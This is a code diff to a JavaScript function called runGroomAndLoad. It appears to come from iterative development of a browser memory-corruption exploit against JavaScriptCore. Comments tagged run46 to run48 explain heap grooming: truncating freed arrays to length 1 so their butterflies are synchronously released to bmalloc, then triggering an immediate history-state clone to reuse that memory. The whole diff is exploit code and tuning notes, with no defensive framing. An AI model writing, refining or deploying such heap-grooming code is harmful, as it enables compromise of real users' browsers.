@@ -1300,39 +1300,30 @@ function runGroomAndLoad() {
 
     const channel2 = new MessageChannel();
     channel2.port2.onmessage = function () {
-      // run47: zero freed holes' .length, then GC-pressure + tick before clone.
-      // Seps/guard (indices 1,3,5) stay alive via keepAlive.
+      // run48: .length=1 (not .length=0) forces JSC to call reallocateAndShrinkButterfly.
+      // When newLen << vectorLength, JSC synchronously frees the old large butterfly to
+      // bmalloc and allocates a tiny 1-slot butterfly. No GC cycle needed.
+      // run46 proved .length=0 does NOT synchronously free; run47 GC pressure insufficient.
       try {
-        if (holes[0]) holes[0].length = 0;
-        if (holes[2]) holes[2].length = 0;
-        if (holes[4]) holes[4].length = 0;
-        if (holes[6]) holes[6].length = 0;
+        if (holes[0]) holes[0].length = 1;
+        if (holes[2]) holes[2].length = 1;
+        if (holes[4]) holes[4].length = 1;
+        if (holes[6]) holes[6].length = 1;
         holes.length = 0;
       } catch (_) {}
       outerGraph = null;
       fillerGraph = null;
-      // run47: .length=0 does NOT synchronously release butterfly to allocator (run46 proved).
-      // GC is required. Pressure via plain {} objects → JSCell pool, NOT JSValue Gigacage.
-      // This triggers a JSC GC cycle that also collects the freed hole JSArrays,
-      // freeing their butterflies to the bmalloc large-object freelist.
-      // setTimeout(0) gives GC one event-loop tick to complete before the clone.
+      // Immediate clone — finalHole butterfly freed synchronously by .length=1 above.
       try {
-        const _press = new Array(200000);
-        for (let _pi = 0; _pi < 200000; _pi++) _press[_pi] = {};
-        _press.length = 0;
-      } catch (_) {}
-      setTimeout(function () {
-        try {
-          loadHistoryCritical();
-          try { history.replaceState(null, ""); } catch (_) {}
-        } catch (error) {
-          try { clearPredecessor(); } catch {}
-          retrySafe = true;
-          compositionError = error;
-          compositionState = -1;
-        }
-        reportComposition();
-      }, 0);
+        loadHistoryCritical();
+        try { history.replaceState(null, ""); } catch (_) {}
+      } catch (error) {
+        try { clearPredecessor(); } catch {}
+        retrySafe = true;
+        compositionError = error;
+        compositionState = -1;
+      }
+      reportComposition();
     };
     channel2.port1.postMessage(0); // no transferables — just trigger async delivery
     channel2.port1.close();
